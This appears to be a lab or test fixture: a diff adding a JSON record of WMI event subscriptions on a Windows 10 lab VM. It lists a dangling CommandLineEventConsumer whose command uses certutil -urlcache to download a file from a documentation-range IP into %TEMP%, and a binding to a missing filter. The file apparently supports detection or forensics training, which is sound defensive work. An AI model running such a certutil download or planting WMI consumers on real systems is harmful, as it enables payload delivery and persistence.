@@ -1,0 +1,34 @@
+{
+  "schema_version": "1.0",
+  "collected_at": "2026-11-20T09:05:00Z",
+  "host": {
+    "hostname": "NT230-LAB-W10",
+    "os": "Windows 10 22H2 (19045)",
+    "vm": true
+  },
+  "scope": [
+    "root\\subscription"
+  ],
+  "filters": [],
+  "consumers": [
+    {
+      "name": "Dangling Certutil Consumer",
+      "namespace": "root\\subscription",
+      "class": "CommandLineEventConsumer",
+      "properties": {
+        "CommandLineTemplate": "certutil.exe -urlcache -f http://198.51.100.23/p.txt %TEMP%\\p.txt"
+      },
+      "creator_sid": "S-1-5-21-1004336348-1177238915-682003330-1001",
+      "creator_user": "NT230LAB\\student"
+    }
+  ],
+  "bindings": [
+    {
+      "filter_name": "MissingFilter_4a9c",
+      "filter_namespace": "root\\subscription",
+      "consumer_name": "Dangling Certutil Consumer",
+      "consumer_namespace": "root\\subscription",
+      "creator_sid": "S-1-5-21-1004336348-1177238915-682003330-1001"
+    }
+  ]
+}
